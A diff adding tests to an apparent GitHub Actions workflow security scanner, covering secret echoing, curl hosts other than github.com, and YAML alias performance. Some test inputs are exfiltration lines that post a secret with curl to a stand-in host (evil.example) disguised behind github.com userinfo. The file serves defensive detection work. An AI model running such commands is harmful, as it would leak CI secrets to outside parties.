@@ -189,3 +189,94 @@ describe("the new scans stay linear", () => {
     });
   }
 });
+
+describe("a secret that is only tested or compared is not echoed", () => {
+  const echo = (line: string) => found(steps("      - run: |", `          ${line}`));
+  const quiet = [
+    `echo "has_key=\${{ secrets.KEY != '' }}" >> "$GITHUB_OUTPUT"`,
+    `echo "mode=\${{ secrets.KEY && 'full' || 'dry' }}"`,
+    `echo \${{ secrets.KEY == '' }}`,
+    `echo \${{ '' != secrets.KEY }}`,
+    "echo ${{ !secrets.KEY }}",
+    "echo ${{ secrets['KEY'] < 1 }}",
+    "echo ${{ 1 >= secrets.KEY }}",
+    `if [ "\${{ secrets.KEY == '' }}" = true ]; then curl https://example.com; fi`,
+  ];
+  for (const line of quiet) {
+    it(`quiet: ${line}`, async () => {
+      expect(await echo(line)).toEqual([]);
+    });
+  }
+
+  const loud = [
+    "echo ${{ secrets.KEY }}",
+    "echo ${{ secrets.KEY || 'd' }}",
+    "echo ${{ inputs.key || secrets.KEY }}",
+    "echo ${{ inputs.a == 'b' && secrets.KEY }}",
+    "echo ${{ secrets.OTHER && secrets.KEY }}",
+    "echo ${{ secrets.KEY != '' && secrets.KEY || 'none' }}",
+    "echo ${{ format('{0}', secrets.KEY) }}",
+  ];
+  for (const line of loud) {
+    it(`loud: ${line}`, async () => {
+      expect(await echo(line)).toEqual(ECHOED);
+    });
+  }
+});
+
+describe("curl hosts that are not github.com", () => {
+  const send = (url: string) => found(steps(`      - run: curl -d \${{ secrets.T }} ${url}`));
+
+  it("github.com as userinfo or a prefix is reported", async () => {
+    for (const url of ["https://github.com:x@evil.example/", "https://github.com:443@evil.example/"]) {
+      expect(await send(url)).toEqual([["high", "secret_exposure", "jobs.j.steps[0]"]]);
+    }
+  });
+
+  it("github.com itself, with or without a port or path, is not", async () => {
+    for (const url of ["https://github.com", "https://github.com/a", "https://api.github.com:443/x", '"https://github.com"']) {
+      expect(await send(url)).toEqual([]);
+    }
+  });
+});
+
+describe("one long value on every job or step through an alias", () => {
+  const many = (n: number, line: (i: number) => string) => Array.from({ length: n }, (_, i) => line(i));
+  const jobs = (anchor: string, n: number, body: string) =>
+    ["on: [push]", "permissions: {}", `x: &v ${anchor}`, "jobs:", ...many(n, (i) => `  j${i}: ${body}`)].join("\n");
+  const inSteps = (anchor: string, body: string) =>
+    ["on: [push]", "permissions: {}", `x: &v ${anchor}`, "jobs:", "  j:", "    steps:", ...many(900, () => `      - ${body}`)].join("\n");
+  const long = "A".repeat(20_000);
+  const labels = `[${many(15_000, () => "a").join(",")}]`;
+  const elevens = `[${many(2_500, () => "abcdefghijk").join(",")}]`;
+
+  const shapes: Array<[string, string]> = [
+    ["a long runner label", jobs(long, 2000, "{runs-on: *v}")],
+    ["a long runner list", jobs(labels, 1200, "{runs-on: *v}")],
+    ["a list of labels of the matching length", jobs(elevens, 1200, "{runs-on: *v}")],
+    ["a long list in the labels form", jobs(labels, 900, "{runs-on: {labels: *v}}")],
+    ["a long job uses", jobs(long, 2000, "{uses: *v}")],
+    ["a long docker uses", inSteps(`docker://${long}`, "uses: *v")],
+    ["a long job env string", jobs(long, 900, "{env: *v, with: *v, secrets: *v}")],
+    ["a long step run, env and input", inSteps(long, "{run: *v, env: {a: *v}, with: {b: *v}}")],
+  ];
+
+  /** Best of three of the smaller of wall and CPU time, so a busy machine does not fail it. */
+  const fastest = async (workflow: string) => {
+    let best = Infinity;
+    for (let i = 0; i < 3; i++) {
+      const wall = performance.now();
+      const cpu = process.cpuUsage();
+      await run(workflow);
+      const { user, system } = process.cpuUsage(cpu);
+      best = Math.min(best, performance.now() - wall, (user + system) / 1000);
+    }
+    return best;
+  };
+
+  for (const [what, workflow] of shapes) {
+    it(what, async () => {
+      expect(await fastest(workflow)).toBeLessThan(400);
+    });
+  }
+});
